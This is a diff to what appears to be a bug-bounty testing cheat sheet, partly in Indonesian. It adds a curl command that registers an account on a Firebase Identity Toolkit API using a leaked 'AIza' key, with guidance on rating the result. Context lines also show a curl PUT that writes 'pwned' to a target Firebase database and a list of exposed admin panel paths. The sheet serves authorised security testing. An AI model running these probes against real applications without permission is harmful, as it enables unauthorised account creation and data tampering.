@@ -1371,6 +1371,20 @@ curl -s -X PUT "https://TARGET-APP.firebaseio.com/test.json" -d '"pwned"'
 # If success -> open write -> Critical
 ```
 
+### Firebase / Identity Toolkit leaked `AIza` key (jangan langsung Low)
+
+```bash
+# Akun sendiri saja, prefix poc-security-<ts>. Jangan email karyawan.
+curl -sk -X POST \
+  "https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=AIza..." \
+  -H "Content-Type: application/json" \
+  -d '{"email":"poc-security-<ts>@YOURDOMAIN","password":"Test12345!","returnSecureToken":true}'
+```
+
+`CONFIGURATION_NOT_FOUND` = Maps/analytics (Low). `idToken` + app yang percaya
+domain email tanpa verifikasi = unauth registration / internal access (High/Critical).
+Detail: `hunt-source-leak` Phase 9.
+
 ### Exposed Admin Panels
 ```bash
 /jenkins       /grafana       /kibana        /elasticsearch
